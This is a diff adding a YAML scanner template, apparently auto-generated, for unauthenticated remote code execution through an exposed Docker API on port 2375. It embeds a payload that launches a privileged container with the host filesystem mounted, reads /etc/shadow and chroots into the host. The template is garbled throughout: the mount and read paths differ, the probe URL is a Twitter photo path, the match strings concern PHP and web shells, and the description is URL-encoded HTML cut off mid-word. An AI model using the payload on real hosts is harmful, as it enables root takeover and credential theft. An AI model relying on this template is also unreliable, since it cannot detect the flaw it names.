@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-6268'
+Name: 'Easy RCE using Docker API 复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/ptswarm/status/1338477426276511749/photo/1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Easy RCE using Docker API 复现
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/X9AmCBmb0dW0mS06ZTKuzg"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cstrong%3E漏洞来源：%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Ca href="https://twitter.com/ptswarm/status/1338477426276511749/photo/1"%3Ehttps://twitter.com/ptswarm/status/1338477426276511749/photo/1%3C/a%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epayload: 
+  docker -H x.x.x.x:2375 run --rm -it --privileged --net=host -v /:/mut alpine
+  File Access: cat /mnt/etc/shadow 
+  RCE: chroot /mnt
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3E原理：%3C/strong%3E%3C/p%3E
+  %3Cp%3EDocker 提供了远程管理接口。%3C/p%3E
+  %3Cp%3EDocker Daemon 作为守护进程，运行在后台，可以执行发送到管理接口上的 Docker 命令%3C/p%3E
+  %3Cp%3E端口 2375：未加密的 docker socket, 远程 root 无密码访问主机%3C/p%3E
+  %3Cp%3E%3Cstrong%3E复现环境：%3C/strong%3E%3C/p%3E
+  %3Cp%3Ekali%3C/p%3E
+  %3Cp%3Ecentos%3C/p%3E
+  %3Cp%3E各安装 docker%3C/p%3E
+  %3Cp%3E安装 centos 因为现装的，啥环境都没%3C/p%3E
+  %3Ch1%3Edocker 安装：%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esudo apt -y install curl gnupg2 apt-transport-https software-properties-common ca-certificates
+  curl -fsSL https://download.docker.com/linux/debian/gpg | sudo apt-ke
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12309）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112309
+  https://mp.weixin.qq.com/s/X9AmCBmb0dW0mS06ZTKuzg
+  https://poc.xsssql.com/ueditor/php/upload/image/20240630/1719682492250771.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Easy RCE using Docker API 复现
+    Description: |
+      【语料描述】Easy RCE using Docker API 复现
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/X9AmCBmb0dW0mS06ZTKuzg"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cstrong%3E漏洞来源：%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Ca href="https://twitter.com/ptswarm/status/1338477426276511749/photo/1"%3Ehttps://twitter.com/ptswarm/status/1338477426276511749/photo/1%3C/a%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epayload: 
+      docker -H x.x.x.x:2375 run --rm -it --privileged --net=host -v /:/mut alpine
+      File Access: cat /mnt/etc/shadow 
+      RCE: chroot /mnt
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3E原理：%3C/strong%3E%3C/p%3E
+      %3Cp%3EDocker 提供了远程管理接口。%3C/p%3E
+      %3Cp%3EDocker Daemon 作为守护进程，运行在后台，可以执行发送到管理接口上的 Docker 命令%3C/p%3E
+      %3Cp%3E端口 2375：未加密的 docker socket, 远程 root 无密码访问主机%3C/p%3E
+      %3Cp%3E%3Cstrong%3E复现环境：%3C/strong%3E%3C/p%3E
+      %3Cp%3Ekali%3C/p%3E
+      %3Cp%3Ecentos%3C/p%3E
+      %3Cp%3E各安装 docker%3C/p%3E
+      %3Cp%3E安装 centos 因为现装的，啥环境都没%3C/p%3E
+      %3Ch1%3Edocker 安装：%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esudo apt -y install curl gnupg2 apt-transport-https software-properties-common ca-certificates
+      curl -fsSL https://download.docker.com/linux/debian/gpg | sudo apt-ke
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12309）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12309)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12309). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
